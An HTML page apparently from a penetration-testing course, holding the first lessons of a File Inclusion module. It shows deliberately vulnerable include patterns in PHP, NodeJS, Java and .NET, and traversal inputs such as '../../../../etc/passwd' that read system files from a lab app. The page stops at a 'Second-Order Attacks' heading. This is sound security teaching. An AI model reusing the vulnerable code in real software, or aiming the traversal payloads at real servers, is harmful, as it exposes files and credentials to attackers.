@@ -1,0 +1,1133 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>File Inclusion · HTB Academy Library</title>
+<meta name="description" content="Many modern back end languages, such as PHP , Javascript , or Java , use HTTP parameters to specify what is shown on the web page, which allows for building dynamic web pages, reduces the script&#39;s overall size, and…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">File Inclusion</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>File Inclusion</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=penetration-tester">Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=web-penetration-tester">Web Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a></div>
+    <h1>File Inclusion</h1>
+    <p class="module-summary">Many modern back end languages, such as PHP , Javascript , or Java , use HTTP parameters to specify what is shown on the web page, which allows for building dynamic web pages, reduces the script&#39;s overall size, and…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>11 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±60 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>33 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>13.147 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="file-inclusion" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/file-inclusion.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Intro to File Inclusions<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Many modern back-end languages, such as <code>PHP</code>, <code>Javascript</code>, or <code>Java</code>, use HTTP parameters to specify what is shown on the web page, which allows for building dynamic web pages, reduces the script's overall size, and simplifies the code. In such cases, parameters are used to specify which resource is shown on the page. If such functionalities are not securely coded, an attacker may manipulate these parameters to display the content of any local file on the hosting server, leading to a <a href="https://owasp.org/www-project-web-security-testing-guide/v42/4-Web_Application_Security_Testing/07-Input_Validation_Testing/11.1-Testing_for_Local_File_Inclusion" target="_blank" rel="noopener noreferrer">Local File Inclusion (LFI)</a> vulnerability.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">Local File Inclusion (LFI)</h2>
+<p>The most common place we usually find LFI within is templating engines. In order to have most of the web application looking the same when navigating between pages, a templating engine displays a page that shows the common static parts, such as the <code>header</code>, <code>navigation bar</code>, and <code>footer</code>, and then dynamically loads other content that changes between pages. Otherwise, every page on the server would need to be modified when changes are made to any of the static parts. This is why we often see a parameter like <code>/index.php?page=about</code>, where <code>index.php</code> sets static content (e.g. header/footer), and then only pulls the dynamic content specified in the parameter, which in this case may be read from a file called <code>about.php</code>. As we have control over the <code>about</code> portion of the request, it may be possible to have the web application grab other files and display them on the page.</p>
+<p>LFI vulnerabilities can lead to source code disclosure, sensitive data exposure, and even remote code execution under certain conditions. Leaking source code may allow attackers to test the code for other vulnerabilities, which may reveal previously unknown vulnerabilities. Furthermore, leaking sensitive data may enable attackers to enumerate the remote server for other weaknesses or even leak credentials and keys that may allow them to access the remote server directly. Under specific conditions, LFI may also allow attackers to execute code on the remote server, which may compromise the entire back-end server and any other servers connected to it.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">Examples of Vulnerable Code</h2>
+<p>Let's look at some examples of code vulnerable to File Inclusion to understand how such vulnerabilities occur. As mentioned earlier, file Inclusion vulnerabilities can occur in many of the most popular web servers and development frameworks, like <code>PHP</code>, <code>NodeJS</code>, <code>Java</code>, <code>.Net</code>, and many others. Each of them has a slightly different approach to including local files, but they all share one common thing: loading a file from a specified path.</p>
+<p>Such a file could be a dynamic header or different content based on the user-specified language. For example, the page may have a <code>?language</code> GET parameter, and if a user changes the language from a drop-down menu, then the same page would be returned but with a different <code>language</code> parameter (e.g. <code>?language=es</code>). In such cases, changing the language may change the directory the web application is loading the pages from (e.g. <code>/en/</code> or <code>/es/</code>). If we have control over the path being loaded, then we may be able to exploit this vulnerability to read other files and potentially reach remote code execution.</p>
+<h4>PHP</h4>
+<p>In <code>PHP</code>, we may use the <code>include()</code> function to load a local or a remote file as we load a page. If the <code>path</code> passed to the <code>include()</code> is taken from a user-controlled parameter, like a <code>GET</code> parameter, and <code>the code does not explicitly filter and sanitize the user input</code>, then the code becomes vulnerable to File Inclusion. The following code snippet shows an example of that:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>])) {
+    <span class="hljs-keyword">include</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>]);
+}
+</code></pre></div><p>We see that the <code>language</code> parameter is directly passed to the <code>include()</code> function. So, any path we pass in the <code>language</code> parameter will be loaded on the page, including any local files on the back-end server. This is not exclusive to the <code>include()</code> function, as there are many other PHP functions that would lead to the same vulnerability if we had control over the path passed into them. Such functions include <code>include_once()</code>, <code>require()</code>, <code>require_once()</code>, <code>file_get_contents()</code>, and several others as well.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> In this module, we will mostly focus on PHP web applications running on a Linux back-end server. However, most techniques and attacks would work on the majority of other frameworks, so our examples would be the same with a web application written in any other language.</p>
+    </div>
+</div>
+<h4>NodeJS</h4>
+<p>Just as the case with PHP, NodeJS web servers may also load content based on an HTTP parameters. The following is a basic example of how a GET parameter <code>language</code> is used to control what data is written to a page:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">if</span>(req.<span class="hljs-property">query</span>.<span class="hljs-property">language</span>) {
+    fs.<span class="hljs-title function_">readFile</span>(path.<span class="hljs-title function_">join</span>(__dirname, req.<span class="hljs-property">query</span>.<span class="hljs-property">language</span>), <span class="hljs-keyword">function</span> (<span class="hljs-params">err, data</span>) {
+        res.<span class="hljs-title function_">write</span>(data);
+    });
+}
+</code></pre></div><p>As we can see, whatever parameter passed from the URL gets used by the <code>readfile</code> function, which then writes the file content in the HTTP response. Another example is the <code>render()</code> function in the <code>Express.js</code> framework. The following example shows how the <code>language</code> parameter is used to determine which directory to pull the <code>about.html</code> page from:</p>
+<div class="code-block"><div class="code-head"><span>js</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-js">app.<span class="hljs-title function_">get</span>(<span class="hljs-string">"/about/:language"</span>, <span class="hljs-keyword">function</span>(<span class="hljs-params">req, res</span>) {
+    res.<span class="hljs-title function_">render</span>(<span class="hljs-string">`/<span class="hljs-subst">${req.params.language}</span>/about.html`</span>);
+});
+</code></pre></div><p>Unlike our earlier examples where GET parameters were specified after a (<code>?</code>) character in the URL, the above example takes the parameter from the URL path (e.g. <code>/about/en</code> or <code>/about/es</code>). As the parameter is directly used within the <code>render()</code> function to specify the rendered file, we can change the URL to show a different file instead.</p>
+<h4>Java</h4>
+<p>The same concept applies to many other web servers. The following examples show how web applications for a Java web server may include local files based on the specified parameter, using the <code>include</code> function:</p>
+<div class="code-block"><div class="code-head"><span>jsp</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-jsp">&lt;c:<span class="hljs-type">if</span> <span class="hljs-variable">test</span><span class="hljs-operator">=</span><span class="hljs-string">"${not empty param.language}"</span>&gt;
+    &lt;jsp:<span class="hljs-type">include</span> <span class="hljs-variable">file</span><span class="hljs-operator">=</span><span class="hljs-string">"&lt;%= request.getParameter('language') %&gt;"</span> /&gt;
+&lt;/c:<span class="hljs-keyword">if</span>&gt;
+</code></pre></div><p>The <code>include</code> function may take a file or a page URL as its argument and then renders the object into the front-end template, similar to the ones we saw earlier with NodeJS. The <code>import</code> function may also be used to render a local file or a URL, such as the following example:</p>
+<div class="code-block"><div class="code-head"><span>jsp</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-jsp">&lt;c:<span class="hljs-type">import</span> <span class="hljs-variable">url</span><span class="hljs-operator">=</span> <span class="hljs-string">"&lt;%= request.getParameter('language') %&gt;"</span>/&gt;
+</code></pre></div><h4>.NET</h4>
+<p>Finally, let's take an example of how File Inclusion vulnerabilities may occur in .NET web applications. The <code>Response.WriteFile</code> function works very similarly to all of our earlier examples, as it takes a file path for its input and writes its content to the response. The path may be retrieved from a GET parameter for dynamic content loading, as follows:</p>
+<div class="code-block"><div class="code-head"><span>cs</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-cs">@if (!<span class="hljs-built_in">string</span>.IsNullOrEmpty(HttpContext.Request.Query[<span class="hljs-string">'language'</span>])) {
+    &lt;% Response.WriteFile(<span class="hljs-string">"&lt;% HttpContext.Request.Query['language'] %&gt;"</span>); %&gt; 
+}
+</code></pre></div><p>Furthermore, the <code>@Html.Partial()</code> function may also be used to render the specified file as part of the front-end template, similarly to what we saw earlier:</p>
+<div class="code-block"><div class="code-head"><span>cs</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-cs">@Html.Partial(HttpContext.Request.Query[<span class="hljs-string">'language'</span>])
+</code></pre></div><p>Finally, the <code>include</code> function may be used to render local files or remote URLs, and may also execute the specified files as well:</p>
+<div class="code-block"><div class="code-head"><span>cs</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-cs">&lt;!--<span class="hljs-meta">#include file="&lt;% HttpContext.Request.Query['language'] %&gt;"--&gt;</span>
+</code></pre></div><h2 id="section-1-h2-3" class="anchored">Read vs Execute</h2>
+<p>From all of the above examples, we can see that File Inclusion vulnerabilities may occur in any web server and any development frameworks, as all of them provide functionalities for loading dynamic content and handling front-end templates.</p>
+<p>The most important thing to keep in mind is that <code>some of the above functions only read the content of the specified files, while others also execute the specified files</code>. Furthermore, some of them allow specifying remote URLs, while others only work with files local to the back-end server.</p>
+<p>The following table shows which functions may execute files and which only read file content:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Function</strong></th>
+<th style="text-align:center"><strong>Read Content</strong></th>
+<th style="text-align:center"><strong>Execute</strong></th>
+<th style="text-align:center"><strong>Remote URL</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>PHP</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include()</code>/<code>include_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>require()</code>/<code>require_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><code>file_get_contents()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>fopen()</code>/<code>file()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><strong>NodeJS</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>fs.readFile()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><code>fs.sendFile()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><code>res.render()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><strong>Java</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><code>import</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><strong>.NET</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>@Html.Partial()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><code>@Html.RemotePartial()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>Response.WriteFile()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><code>include</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+</tbody>
+</table></div><p>This is a significant difference to note, as executing files may allow us to execute functions and eventually lead to code execution, while only reading the file's content would only let us to read the source code without code execution. Furthermore, if we had access to the source code in a whitebox exercise or in a code audit, knowing these actions helps us in identifying potential File Inclusion vulnerabilities, especially if they had user-controlled input going into them.</p>
+<p>In all cases, File Inclusion vulnerabilities are critical and may eventually lead to compromising the entire back-end server. Even if we were only able to read the web application source code, it may still allow us to compromise the web application, as it may reveal other vulnerabilities as mentioned earlier, and the source code may also contain database keys, admin credentials, or other sensitive information.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Local File Inclusion (LFI)<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Now that we understand what File Inclusion vulnerabilities are and how they occur, we can start learning how we can exploit these vulnerabilities in different scenarios to be able to read the content of local files on the back-end server.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Basic LFI</h2>
+<p>The exercise we have at the end of this section shows us an example of a web app that allows users to set their language to either English or Spanish:
+<img class="md-image" src="../../assets/media/15/1540377a246cb558.webp" alt="Webpage showing 'Inlane Freight' with a language dropdown menu open, displaying options for 'English' and 'Spanish'." width="1368" height="415" loading="lazy" decoding="async" data-full="../../assets/media/15/1540377a246cb558.webp" data-caption="Webpage showing 'Inlane Freight' with a language dropdown menu open, displaying options for 'English' and 'Spanish'."></p>
+<p>If we select a language by clicking on it (e.g. <code>Spanish</code>), we see that the content text changes to spanish:
+<img class="md-image" src="../../assets/media/f2/f2462818ace8e18f.webp" alt="Shipping containers stacked at a port with cranes in the background, illustrating the history and industry of container shipping." width="1587" height="728" loading="lazy" decoding="async" data-full="../../assets/media/f2/f2462818ace8e18f.webp" data-caption="Shipping containers stacked at a port with cranes in the background, illustrating the history and industry of container shipping."></p>
+<p>We also notice that the URL includes a <code>language</code> parameter that is now set to the language we selected (<code>es.php</code>). There are several ways the content could be changed to match the language we specified. It may be pulling the content from a different database table based on the specified parameter, or it may be loading an entirely different version of the web app. However, as previously discussed, loading part of the page using template engines is the easiest and most common method utilized.</p>
+<p>So, if the web application is indeed pulling a file that is now being included in the page, we may be able to change the file being pulled to read the content of a different local file. Two common readable files that are available on most back-end servers are <code>/etc/passwd</code> on Linux and <code>C:\Windows\boot.ini</code> on Windows. So, let's change the parameter from <code>es</code> to <code>/etc/passwd</code>:
+<img class="md-image" src="../../assets/media/fc/fc9c05af30818c29.webp" alt="Shipping containers and cranes at a port, with a list of system user accounts displayed." width="1582" height="685" loading="lazy" decoding="async" data-full="../../assets/media/fc/fc9c05af30818c29.webp" data-caption="Shipping containers and cranes at a port, with a list of system user accounts displayed."></p>
+<p>As we can see, the page is indeed vulnerable, and we are able to read the content of the <code>passwd</code> file and identify what users exist on the back-end server.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Path Traversal</h2>
+<p>In the earlier example, we read a file by specifying its <code>absolute path</code> (e.g. <code>/etc/passwd</code>). This would work if the whole input was used within the <code>include()</code> function without any additions, like the following example:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">include</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>]);
+</code></pre></div><p>In this case, if we try to read <code>/etc/passwd</code>, then the <code>include()</code> function would fetch that file directly. However, in many occasions, web developers may append or prepend a string to the <code>language</code> parameter. For example, the <code>language</code> parameter may be used for the filename, and may be added after a directory, as follows:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">include</span>(<span class="hljs-string">"./languages/"</span> . <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>]);
+</code></pre></div><p>In this case, if we attempt to read <code>/etc/passwd</code>, then the path passed to <code>include()</code> would be (<code>./languages//etc/passwd</code>), and as this file does not exist, we will not be able to read anything:
+<img class="md-image" src="../../assets/media/66/66049c8625bee7f1.webp" alt="Shipping containers and cranes at a port with PHP include error messages displayed." width="1592" height="379" loading="lazy" decoding="async" data-full="../../assets/media/66/66049c8625bee7f1.webp" data-caption="Shipping containers and cranes at a port with PHP include error messages displayed."></p>
+<p>As expected, the verbose error returned shows us the string passed to the <code>include()</code> function, stating that there is no <code>/etc/passwd</code> in the languages directory.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> We are only enabling PHP errors on this web application for educational purposes, so we can properly understand how the web application is handling our input. For production web applications, such errors should never be shown. Furthermore, all of our attacks should be possible without errors, as they do not rely on them.</p>
+    </div>
+</div>
+<p>We can easily bypass this restriction by traversing directories using <code>relative paths</code>. To do so, we can add <code>../</code> before our file name, which refers to the parent directory. For example, if the full path of the languages directory is <code>/var/www/html/languages/</code>, then using <code>../index.php</code> would refer to the <code>index.php</code> file on the parent directory (i.e. <code>/var/www/html/index.php</code>).</p>
+<p>So, we can use this trick to go back several directories until we reach the root path (i.e. <code>/</code>), and then specify our absolute file path (e.g. <code>../../../../etc/passwd</code>), and the file should exist:
+<img class="md-image" src="../../assets/media/04/04ffa10ee8eb1720.webp" alt="Shipping containers and cranes at a port with a list of system user accounts displayed." width="1580" height="685" loading="lazy" decoding="async" data-full="../../assets/media/04/04ffa10ee8eb1720.webp" data-caption="Shipping containers and cranes at a port with a list of system user accounts displayed."></p>
+<p>As we can see, this time we were able to read the file regardless of the directory we were in. This trick would work even if the entire parameter was used in the <code>include()</code> function, so we can default to this technique, and it should work in both cases. Furthermore, if we were at the root path (<code>/</code>) and used <code>../</code> then we would still remain in the root path. So, if we were not sure of the directory the web application is in, we can add <code>../</code> many times, and it should not break the path (even if we do it a hundred times!).</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> It can always be useful to be efficient and not add unnecessary <code>../</code> several times, especially if we were writing a report or writing an exploit. So, always try to find the minimum number of <code>../</code> that works and use it. You may also be able to calculate how many directories you are away from the root path and use that many. For example, with <code>/var/www/html/</code> we are <code>3</code> directories away from the root path, so we can use <code>../</code> 3 times (i.e. <code>../../../</code>).</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-3" class="anchored">Filename Prefix</h2>
+<p>In our previous example, we used the <code>language</code> parameter after the directory, so we could traverse the path to read the <code>passwd</code> file. On some occasions, our input may be appended after a different string. For example, it may be used with a prefix to get the full filename, like the following example:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">include</span>(<span class="hljs-string">"lang_"</span> . <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>]);
+</code></pre></div><p>In this case, if we try to traverse the directory with <code>../../../etc/passwd</code>, the final string would be <code>lang_../../../etc/passwd</code>, which is invalid:
+<img class="md-image" src="../../assets/media/90/90de441bf4e54ea0.webp" alt="Shipping containers and cranes at a port with a PHP include error message displayed." width="1395" height="261" loading="lazy" decoding="async" data-full="../../assets/media/90/90de441bf4e54ea0.webp" data-caption="Shipping containers and cranes at a port with a PHP include error message displayed."></p>
+<p>As expected, the error tells us that this file does not exist. so, instead of directly using path traversal, we can prefix a <code>/</code> before our payload, and this should consider the prefix as a directory, and then we should bypass the filename and be able to traverse directories:
+<img class="md-image" src="../../assets/media/fe/fe83edee348df204.webp" alt="Shipping containers and cranes at a port with a list of system user accounts displayed." width="1398" height="352" loading="lazy" decoding="async" data-full="../../assets/media/fe/fe83edee348df204.webp" data-caption="Shipping containers and cranes at a port with a list of system user accounts displayed."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> This may not always work, as in this example a directory named <code>lang_/</code> may not exist, so our relative path may not be correct. Furthermore, <code>any prefix appended to our input may break some file inclusion techniques</code> we will discuss in upcoming sections, like using PHP wrappers and filters or RFI.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-4" class="anchored">Appended Extensions</h2>
+<p>Another very common example is when an extension is appended to the <code>language</code> parameter, as follows:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">include</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>] . <span class="hljs-string">".php"</span>);
+</code></pre></div><p>This is quite common, as in this case, we would not have to write the extension every time we need to change the language. This may also be safer as it may restrict us to only including PHP files. In this case, if we try to read <code>/etc/passwd</code>, then the file included would be <code>/etc/passwd.php</code>, which does not exist:
+<img class="md-image" src="../../assets/media/36/36a53bbb3a579dd3.webp" alt="Shipping containers and cranes at a port with PHP include error messages displayed." width="1582" height="509" loading="lazy" decoding="async" data-full="../../assets/media/36/36a53bbb3a579dd3.webp" data-caption="Shipping containers and cranes at a port with PHP include error messages displayed."></p>
+<p>There are several techniques that we can use to bypass this, and we will discuss them in upcoming sections.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Exercise:</b> Try to read any php file (e.g. index.php) through LFI, and see whether you would get its source code or if the file gets rendered as HTML instead.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-5" class="anchored">Second-Order Attacks</h2>
